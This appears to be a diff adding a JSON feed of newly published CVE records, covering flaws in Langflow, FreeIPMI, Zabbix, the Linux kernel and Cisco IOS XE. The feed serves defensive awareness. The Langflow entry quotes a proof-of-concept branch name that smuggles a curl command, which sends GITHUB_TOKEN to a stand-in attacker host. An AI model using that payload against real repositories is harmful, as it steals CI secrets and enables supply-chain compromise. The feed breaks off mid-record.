@@ -1,0 +1,3172 @@
+{
+  "category": "organizational_awareness",
+  "generated_at": "2026-03-26T09:04:18+00:00",
+  "items": [
+    {
+      "@timestamp": "2026-03-24T13:16:04.030000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Exploit",
+            "Mitigation",
+            "Vendor Advisory"
+          ],
+          "url": "https://github.com/langflow-ai/langflow/security/advisories/GHSA-87cc-65ph-2j4w"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-33475",
+        "verified": true
+      },
+      "vendor": {
+        "name": "docker"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Langflow",
+            "version": "<=1.9.0"
+          }
+        ],
+        "description": "Langflow is a tool for building and deploying AI-powered agents and workflows. An unauthenticated remote shell injection vulnerability exists in multiple GitHub Actions workflows in the Langflow repository prior to version 1.9.0. Unsanitized interpolation of GitHub context variables (e.g., `${{ github.head_ref }}`) in `run:` steps allows attackers to inject and execute arbitrary shell commands via a malicious branch name or pull request title. This can lead to secret exfiltration (e.g., `GITHUB_TOKEN`), infrastructure manipulation, or supply chain compromise during CI/CD execution. Version 1.9.0 patches the vulnerability.\n\n---\n\n### Details\n\nSeveral workflows in `.github/workflows/` and `.github/actions/` reference GitHub context variables directly in `run:` shell commands, such as:\n\n```yaml\nrun: |\n  validate_branch_name \"${{ github.event.pull_request.head.ref }}\"\n```\n\nOr:\n\n```yaml\nrun: npx playwright install ${{ inputs.browsers }} --with-deps\n```\n\nSince `github.head_ref`, `github.event.pull_request.title`, and custom `inputs.*` may contain **user-controlled values**, they must be treated as **untrusted input**. Direct interpolation without proper quoting or sanitization leads to shell command injection.\n\n---\n\n### PoC\n\n1. **Fork** the Langflow repository\n2. **Create a new branch** with the name:\n   ```bash\n   injection-test && curl https://attacker.site/exfil?token=$GITHUB_TOKEN\n   ```\n3. **Open a Pull Request** to the main branch from the new branch\n4. GitHub Actions will run the affected workflow (e.g., `deploy-docs-draft.yml`)\n5. The `run:` step containing:\n   ```yaml\n   echo \"Branch: ${{ github.head_ref }}\"\n   ```\n   Will execute:\n   ```bash\n   echo \"Branch: injection-test\"\n   curl https://attacker.site/exfil?token=$GITHUB_TOKEN\n   ```\n\n6. The attacker receives the CI secret via the exfil URL.\n\n---\n\n### Impact\n\n- **Type:** Shell Injection / Remote Code Execution in CI\n- **Scope:** Any public Langflow fork with GitHub Actions enabled\n- **Impact:** Full access to CI secrets (e.g., `GITHUB_TOKEN`), possibility to push malicious tags or images, tamper with releases, or leak sensitive infrastructure data\n\n---\n\n### Suggested Fix\n\nRefactor affected workflows to **use environment variables** and wrap them in **double quotes**:\n\n```yaml\nenv:\n  BRANCH_NAME: ${{ github.head_ref }}\nrun: |\n  echo \"Branch is: \\\"$BRANCH_NAME\\\"\"\n```\n\nAvoid direct `${{ ... }}` interpolation inside `run:` for any user-controlled value.\n\n---\n\n### Affected Files (Langflow `1.3.4`)\n\n- `.github/actions/install-playwright/action.yml`\n- `.github/workflows/deploy-docs-draft.yml`\n- `.github/workflows/docker-build.yml`\n- `.github/workflows/release_nightly.yml`\n- `.github/workflows/python_test.yml`\n- `.github/workflows/typescript_test.yml`",
+        "description_llm": "An unauthenticated remote shell injection vulnerability exists in multiple GitHub Actions workflows in the Langflow repository prior to version 1.9.0.",
+        "id": "CVE-2026-33475",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T19:13:01.250000+00:00",
+        "poc_available": true,
+        "poc_references": [
+          "https://github.com/langflow-ai/langflow/security/advisories/GHSA-87cc-65ph-2j4w"
+        ],
+        "published": "2026-03-24T13:16:04.030000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 9.1
+        },
+        "severity": "CRITICAL"
+      }
+    },
+    {
+      "@timestamp": "2026-03-24T15:16:35.743000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://ftp.gnu.org/gnu/freeipmi/"
+        },
+        {
+          "tags": [],
+          "url": "https://savannah.gnu.org/bugs/?68140"
+        },
+        {
+          "tags": [],
+          "url": "https://savannah.gnu.org/bugs/?68141"
+        },
+        {
+          "tags": [],
+          "url": "https://savannah.gnu.org/bugs/?68142"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-33554",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Dell"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "FreeIPMI",
+            "version": "<=1.16.17"
+          }
+        ],
+        "description": "ipmi-oem in FreeIPMI before 1.16.17 has exploitable buffer overflows on response messages. The Intelligent Platform Management Interface (IPMI) specification defines a set of interfaces for platform management. It is implemented by a large number of hardware manufacturers to support system management. It is most commonly used for sensor reading (e.g., CPU temperatures through the ipmi-sensors command within FreeIPMI) and remote power control (the ipmipower command). The ipmi-oem client command implements a set of a IPMI OEM commands for specific hardware vendors. If a user has supported hardware, they may wish to use the ipmi-oem command to send a request to a server to retrieve specific information. Three subcommands were found to have exploitable buffer overflows on response messages. They are: \"ipmi-oem dell get-last-post-code - get the last POST code and string describing the error on some Dell servers,\" \"ipmi-oem supermicro extra-firmware-info - get extra firmware info on Supermicro servers,\" and \"ipmi-oem wistron read-proprietary-string - read a proprietary string on Wistron servers.\"",
+        "description_llm": "ipmi-oem in FreeIPMI has exploitable buffer overflows on response messages.",
+        "id": "CVE-2026-33554",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T20:16:30.357000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-24T15:16:35.743000+00:00",
+        "references_count": 4,
+        "score": {
+          "base": 7.5
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-24T19:16:50.893000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://support.zabbix.com/browse/ZBX-27642"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-23924",
+        "verified": true
+      },
+      "vendor": {
+        "name": "docker"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Docker"
+          }
+        ],
+        "description": "Zabbix Agent 2 Docker plugin does not properly sanitize the 'docker.container_info' parameters when forwarding them to the Docker daemon. An attacker capable of invoking Agent 2 can read arbitrary files from running Docker containers by injecting them via the Docker archive API.",
+        "description_llm": "Zabbix Agent 2 Docker plugin does not properly sanitize parameters when forwarding them to the Docker daemon, allowing an attacker to read arbitrary files from running Docker containers.",
+        "id": "CVE-2026-23924",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T15:41:58.280000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-24T19:16:50.893000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": null
+        },
+        "severity": null
+      }
+    },
+    {
+      "@timestamp": "2026-03-25T11:16:32.300000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/01379540452a02bbc52f639d45dd365cd3624efb"
+        },
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/8821e857759be9db3cde337ad328b71fe5c8a55f"
+        },
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/94b9da7e9f958cb3d115b21eff824ecd8c3217aa"
+        },
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/98cd8b4d0b836d3edf70161f40efd9cbb8c8f252"
+        },
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/a0fb59f527d03c60b2cd547cfae4a842ad84670f"
+        },
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/c7c790a07697148c41e2d03eb28efe132adda749"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-23343",
+        "verified": true
+      },
+      "vendor": {
+        "name": "canonical"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Linux kernel"
+          }
+        ],
+        "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nxdp: produce a warning when calculated tailroom is negative\n\nMany ethernet drivers report xdp Rx queue frag size as being the same as\nDMA write size. However, the only user of this field, namely\nbpf_xdp_frags_increase_tail(), clearly expects a truesize.\n\nSuch difference leads to unspecific memory corruption issues under certain\ncircumstances, e.g. in ixgbevf maximum DMA write size is 3 KB, so when\nrunning xskxceiver's XDP_ADJUST_TAIL_GROW_MULTI_BUFF, 6K packet fully uses\nall DMA-writable space in 2 buffers. This would be fine, if only\nrxq->frag_size was properly set to 4K, but value of 3K results in a\nnegative tailroom, because there is a non-zero page offset.\n\nWe are supposed to return -EINVAL and be done with it in such case, but due\nto tailroom being stored as an unsigned int, it is reported to be somewhere\nnear UINT_MAX, resulting in a tail being grown, even if the requested\noffset is too much (it is around 2K in the abovementioned test). This later\nleads to all kinds of unspecific calltraces.\n\n[ 7340.337579] xskxceiver[1440]: segfault at 1da718 ip 00007f4161aeac9d sp 00007f41615a6a00 error 6\n[ 7340.338040] xskxceiver[1441]: segfault at 7f410000000b ip 00000000004042b5 sp 00007f415bffecf0 error 4\n[ 7340.338179]  in libc.so.6[61c9d,7f4161aaf000+160000]\n[ 7340.339230]  in xskxceiver[42b5,400000+69000]\n[ 7340.340300]  likely on CPU 6 (core 0, socket 6)\n[ 7340.340302] Code: ff ff 01 e9 f4 fe ff ff 0f 1f 44 00 00 4c 39 f0 74 73 31 c0 ba 01 00 00 00 f0 0f b1 17 0f 85 ba 00 00 00 49 8b 87 88 00 00 00 <4c> 89 70 08 eb cc 0f 1f 44 00 00 48 8d bd f0 fe ff ff 89 85 ec fe\n[ 7340.340888]  likely on CPU 3 (core 0, socket 3)\n[ 7340.345088] Code: 00 00 00 ba 00 00 00 00 be 00 00 00 00 89 c7 e8 31 ca ff ff 89 45 ec 8b 45 ec 85 c0 78 07 b8 00 00 00 00 eb 46 e8 0b c8 ff ff <8b> 00 83 f8 69 74 24 e8 ff c7 ff ff 8b 00 83 f8 0b 74 18 e8 f3 c7\n[ 7340.404334] Oops: general protection fault, probably for non-canonical address 0x6d255010bdffc: 0000 [#1] SMP NOPTI\n[ 7340.405972] CPU: 7 UID: 0 PID: 1439 Comm: xskxceiver Not tainted 6.19.0-rc1+ #21 PREEMPT(lazy)\n[ 7340.408006] Hardware name: QEMU Standard PC (Q35 + ICH9, 2009), BIOS 1.17.0-5.fc42 04/01/2014\n[ 7340.409716] RIP: 0010:lookup_swap_cgroup_id+0x44/0x80\n[ 7340.410455] Code: 83 f8 1c 73 39 48 ba ff ff ff ff ff ff ff 03 48 8b 04 c5 20 55 fa bd 48 21 d1 48 89 ca 83 e1 01 48 d1 ea c1 e1 04 48 8d 04 90 <8b> 00 48 83 c4 10 d3 e8 c3 cc cc cc cc 31 c0 e9 98 b7 dd 00 48 89\n[ 7340.412787] RSP: 0018:ffffcc5c04f7f6d0 EFLAGS: 00010202\n[ 7340.413494] RAX: 0006d255010bdffc RBX: ffff891f477895a8 RCX: 0000000000000010\n[ 7340.414431] RDX: 0001c17e3fffffff RSI: 00fa070000000000 RDI: 000382fc7fffffff\n[ 7340.415354] RBP: 00fa070000000000 R08: ffffcc5c04f7f8f8 R09: ffffcc5c04f7f7d0\n[ 7340.416283] R10: ffff891f4c1a7000 R11: ffffcc5c04f7f9c8 R12: ffffcc5c04f7f7d0\n[ 7340.417218] R13: 03ffffffffffffff R14: 00fa06fffffffe00 R15: ffff891f47789500\n[ 7340.418229] FS:  0000000000000000(0000) GS:ffff891ffdfaa000(0000) knlGS:0000000000000000\n[ 7340.419489] CS:  0010 DS: 0000 ES: 0000 CR0: 0000000080050033\n[ 7340.420286] CR2: 00007f415bfffd58 CR3: 0000000103f03002 CR4: 0000000000772ef0\n[ 7340.421237] PKRU: 55555554\n[ 7340.421623] Call Trace:\n[ 7340.421987]  <TASK>\n[ 7340.422309]  ? softleaf_from_pte+0x77/0xa0\n[ 7340.422855]  swap_pte_batch+0xa7/0x290\n[ 7340.423363]  zap_nonpresent_ptes.constprop.0.isra.0+0xd1/0x270\n[ 7340.424102]  zap_pte_range+0x281/0x580\n[ 7340.424607]  zap_pmd_range.isra.0+0xc9/0x240\n[ 7340.425177]  unmap_page_range+0x24d/0x420\n[ 7340.425714]  unmap_vmas+0xa1/0x180\n[ 7340.426185]  exit_mmap+0xe1/0x3b0\n[ 7340.426644]  __mmput+0x41/0x150\n[ 7340.427098]  exit_mm+0xb1/0x110\n[ 7340.427539]  do_exit+0x1b2/0x460\n[ 7340.427992]  do_group_exit+0x2d/0xc0\n[ 7340.428477]  get_signal+0x79d/0x7e0\n[ 7340.428957]  arch_do_signal_or_restart+0x34/0x100\n[ 7340.429571]  exit_to_user_mode_loop+0x8e/0x4c0\n[ 7340.430159]  do_syscall_64+0x188/\n---truncated---",
+        "description_llm": "In the Linux kernel, a vulnerability has been resolved that produces a warning when calculated tailroom is negative. This can lead to unspecific memory corruption issues under certain circumstances.",
+        "id": "CVE-2026-23343",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T15:41:33.977000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-25T11:16:32.300000+00:00",
+        "references_count": 6,
+        "score": {
+          "base": null
+        },
+        "severity": null
+      }
+    },
+    {
+      "@timestamp": "2026-03-25T11:16:36.527000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/0e6115c2f2facaed9593c16ad2e5accd487f5c52"
+        },
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/411ba3cd837f7825c0e648e155bc505641f95854"
+        },
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/5de34126fb2edf8ab7f25d677b132e92d8bf9ede"
+        },
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/d1a196e0a6dcddd03748468a0e9e3100790fc85c"
+        },
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/d78e74adc5cfff7afd9d03b9da8058a7e435f9bc"
+        },
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/d9e785bd62d2ac23cf29a75dcfea8c8087fd3870"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-23370",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Dell"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Linux kernel"
+          }
+        ],
+        "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nplatform/x86: dell-wmi-sysman: Don't hex dump plaintext password data\n\nset_new_password() hex dumps the entire buffer, which contains plaintext\npassword data, including current and new passwords. Remove the hex dump\nto avoid leaking credentials.",
+        "description_llm": "A vulnerability in the Linux kernel has been resolved by removing a hex dump of plaintext password data.",
+        "id": "CVE-2026-23370",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T15:41:33.977000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-25T11:16:36.527000+00:00",
+        "references_count": 6,
+        "score": {
+          "base": null
+        },
+        "severity": null
+      }
+    },
+    {
+      "@timestamp": "2026-03-25T16:16:10.520000+00:00",
+      "modified_only": false,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-iosxe-tls-dos-TVgLDEZL"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20004",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "IOS XE Software"
+          }
+        ],
+        "description": "A vulnerability in the TLS library of Cisco IOS XE Software could allow an unauthenticated, adjacent attacker to exhaust the available memory of an affected device.\r\n\r This vulnerability is due to improper management of memory resources during TLS connection setup. An attacker could exploit this vulnerability by repeatedly triggering the conditions that cause the memory increase. This could be done in a variety of ways, such as by repeatedly attempting Extensible Authentication Protocol (EAP) authentication when local EAP is enabled on an affected device or by using a machine-in-the-middle attack and resetting TLS connections between the affected device and other devices. A successful exploit could allow the attacker to exhaust the available memory on an affected device, resulting in an unexpected reload and a denial of service (DoS) condition.",
+        "description_llm": "A vulnerability in the TLS library of Cisco IOS XE Software could allow an unauthenticated, adjacent attacker to exhaust the available memory of an affected device. This vulnerability is due to improper management of memory resources during TLS connection setup.",
+        "id": "CVE-2026-20004",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T16:16:10.520000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-25T16:16:10.520000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.4
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-25T16:16:10.957000+00:00",
+      "modified_only": false,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-asa-ftd-ios-dos-kPEpQGGK"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20012",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Cisco IOS Software"
+          },
+          {
+            "product": "Cisco IOS XE Software"
+          },
+          {
+            "product": "Cisco Secure Firewall Adaptive Security Appliance (ASA) Software"
+          },
+          {
+            "product": "Cisco Secure Firewall Threat Defense (FTD) Software"
+          }
+        ],
+        "description": "A vulnerability in the Internet Key Exchange version 2 (IKEv2) feature of Cisco IOS Software, Cisco IOS XE Software, Cisco Secure Firewall Adaptive Security Appliance (ASA) Software, and Cisco Secure Firewall Threat Defense (FTD) Software could allow an unauthenticated, remote attacker to trigger a memory leak, resulting in a denial of service (DoS) condition on an affected device.\r\n\r This vulnerability is due to improper parsing of IKEv2 packets. An attacker could exploit this vulnerability by sending crafted IKEv2 packets to an affected device. A successful exploit of Cisco IOS Software and IOS XE Software could allow the attacker to cause the affected device to reload, resulting in a DoS condition. A successful exploit of Cisco Secure Firewall ASA Software and Secure FTD Software could allow the attacker to partially exhaust system memory, resulting in system instability, such as the inability to establish new IKEv2 VPN sessions. A manual reboot of the device is required to recover from this condition.",
+        "description_llm": "A vulnerability in the Internet Key Exchange version 2 (IKEv2) feature could allow an unauthenticated, remote attacker to trigger a memory leak, resulting in a denial of service (DoS) condition on an affected device.",
+        "id": "CVE-2026-20012",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T16:16:10.957000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-25T16:16:10.957000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 8.6
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-25T16:16:12.903000+00:00",
+      "modified_only": false,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-scp-dos-duAdXtCg"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20083",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Cisco IOS XE Software"
+          }
+        ],
+        "description": "A vulnerability in the Secure Copy Protocol (SCP) server feature of Cisco IOS XE Software could allow an authenticated, local attacker with low privileges to cause a denial of service (DoS) condition on an affected device.\r\n\r This vulnerability is due to improper handling of a malformed SCP request. An attacker could exploit this vulnerability by issuing a crafted command through SSH. A successful exploit could allow the attacker to cause the device to reload unexpectedly, resulting in a DoS condition.",
+        "description_llm": "A vulnerability in the Secure Copy Protocol (SCP) server feature of Cisco IOS XE Software could allow an authenticated, local attacker with low privileges to cause a denial of service (DoS) condition on an affected device. This vulnerability is due to improper handling of a malformed SCP request.",
+        "id": "CVE-2026-20083",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T16:16:12.903000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-25T16:16:12.903000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 6.5
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-03-25T16:16:13.563000+00:00",
+      "modified_only": false,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-bootp-WuBhNBxA"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20084",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Cisco Catalyst 9000 Series Switches"
+          }
+        ],
+        "description": "A vulnerability in the DHCP snooping feature of Cisco IOS XE Software could allow an unauthenticated, remote attacker to cause BOOTP packets to be forwarded between VLANs, resulting in a denial of service (DoS) condition. \r\n\r This vulnerability is due to improper handling of BOOTP packets on Cisco Catalyst 9000 Series Switches. An attacker could exploit this vulnerability by sending BOOTP request packets to an affected device. A successful exploit could allow an attacker to forward BOOTP packets from one VLAN to another, resulting in BOOTP VLAN leakage and potentially leading to high CPU utilization. This makes the device unreachable (either through console or remote management) and unable to forward traffic, resulting in a DoS condition. \r\n\r Note: This vulnerability can be exploited with either unicast or broadcast BOOTP packets.\r\n\r   There are workarounds that address this vulnerability.",
+        "description_llm": "A vulnerability in the DHCP snooping feature of Cisco IOS XE Software could allow an unauthenticated, remote attacker to cause BOOTP packets to be forwarded between VLANs, resulting in a denial of service (DoS) condition.",
+        "id": "CVE-2026-20084",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T16:16:13.563000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-25T16:16:13.563000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 8.6
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-25T16:16:13.920000+00:00",
+      "modified_only": false,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-wlc-dos-hnX5KGOm"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20086",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Catalyst CW9800 Family"
+          }
+        ],
+        "description": "A vulnerability in the processing of Control and Provisioning of Wireless Access Points (CAPWAP) packets of Cisco IOS XE Wireless Controller Software for the Catalyst CW9800 Family could allow an unauthenticated, remote attacker to cause a denial of service (DoS) condition on an affected device.\r\n\r This vulnerability is due to improper handling of a malformed CAPWAP packet. An attacker could exploit this vulnerability by sending a malformed CAPWAP packet to an affected device. A successful exploit could allow the attacker to cause the affected device to reload unexpectedly, resulting in a DoS condition.",
+        "description_llm": "A vulnerability in the processing of Control and Provisioning of Wireless Access Points (CAPWAP) packets could allow an unauthenticated, remote attacker to cause a denial of service (DoS) condition on an affected device.",
+        "id": "CVE-2026-20086",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T16:16:13.920000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-25T16:16:13.920000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 8.6
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-25T16:16:14.143000+00:00",
+      "modified_only": false,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-xe-secureboot-bypass-B6uYxYSZ"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20104",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Cisco Catalyst 9200 Series Switches"
+          },
+          {
+            "product": "Cisco Catalyst ESS9300 Embedded Series Switches"
+          },
+          {
+            "product": "Cisco Catalyst IE9310 and IE9320 Rugged Series Switches"
+          },
+          {
+            "product": "Cisco IE3500 and IE3505 Rugged Series Switches"
+          }
+        ],
+        "description": "A vulnerability in the bootloader of Cisco IOS XE Software for Cisco Catalyst 9200 Series Switches, Cisco Catalyst ESS9300 Embedded Series Switches, Cisco Catalyst IE9310 and IE9320 Rugged Series Switches, and Cisco IE3500 and IE3505 Rugged Series Switches could allow an authenticated, local attacker with level-15 privileges or an unauthenticated attacker with physical access to an affected device to execute arbitrary code at boot time and break the chain of trust.\r\n\r This vulnerability is due to insufficient validation of software at boot time. An attacker could exploit this vulnerability by manipulating the loaded binaries on an affected device to bypass some of the integrity checks that are performed during the boot process. A successful exploit could allow the attacker to execute code that bypasses the requirement to run Cisco-signed images.\r\n\r Cisco has assigned this security advisory a Security Impact Rating (SIR) of High rather than Medium as the score indicates because this vulnerability allows an attacker to bypass a major security feature of a device.",
+        "description_llm": "A vulnerability in the bootloader of Cisco IOS XE Software for various Cisco switches could allow an authenticated, local attacker or unauthenticated attacker with physical access to execute arbitrary code at boot time and break the chain of trust.",
+        "id": "CVE-2026-20104",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T16:16:14.143000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-25T16:16:14.143000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 6.1
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-03-25T16:16:14.420000+00:00",
+      "modified_only": false,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-vmanage-xss-ZqkhP9W9"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20108",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Cisco Catalyst SD-WAN Manager"
+          }
+        ],
+        "description": "A vulnerability in the web-based management interface of Cisco Catalyst SD-WAN Manager could allow an authenticated, remote attacker to conduct a cross-site scripting (XSS) attack against a user of the interface of an affected device.\r\n\r This vulnerability is due to insufficient validation of user input. An attacker could exploit this vulnerability by persuading a user of the web-based management interface to click a crafted link. A successful exploit could allow the attacker to execute arbitrary script code in the context of the affected interface or access sensitive, browser-based information.",
+        "description_llm": "A vulnerability in the web-based management interface of Cisco Catalyst SD-WAN Manager could allow an authenticated, remote attacker to conduct a cross-site scripting (XSS) attack against a user of the interface of an affected device. This vulnerability is due to insufficient validation of user input.",
+        "id": "CVE-2026-20108",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T16:16:14.420000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-25T16:16:14.420000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 5.4
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-03-25T16:16:14.630000+00:00",
+      "modified_only": false,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-iosxe-mntc-dos-LZweQcyq"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20110",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Cisco IOS XE Software"
+          }
+        ],
+        "description": "A vulnerability in the CLI of Cisco IOS XE Software could allow an authenticated, local attacker to cause a denial of service (DoS) condition on an affected device.\r\n\r This vulnerability exists because incorrect privileges are associated with the start maintenance command. An attacker could exploit this vulnerability by accessing the management CLI of the affected device as a low-privileged user and using the start maintenance command. A successful exploit could allow the attacker to put the device in maintenance mode, which shuts down interfaces, resulting in a denial of service (DoS) condition. In case of exploitation, a device administrator can connect to the CLI and use the stop maintenance command to restore operations.",
+        "description_llm": "A vulnerability in the CLI of Cisco IOS XE Software could allow an authenticated, local attacker to cause a denial of service (DoS) condition on an affected device. An attacker could exploit this vulnerability by accessing the management CLI of the affected device as a low-privileged user and using the start maintenance command.",
+        "id": "CVE-2026-20110",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T16:16:14.630000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-25T16:16:14.630000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 6.5
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-03-25T16:16:15.140000+00:00",
+      "modified_only": false,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-iox-xss-LpGkzwtJ"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20112",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Cisco IOS XE Software"
+          }
+        ],
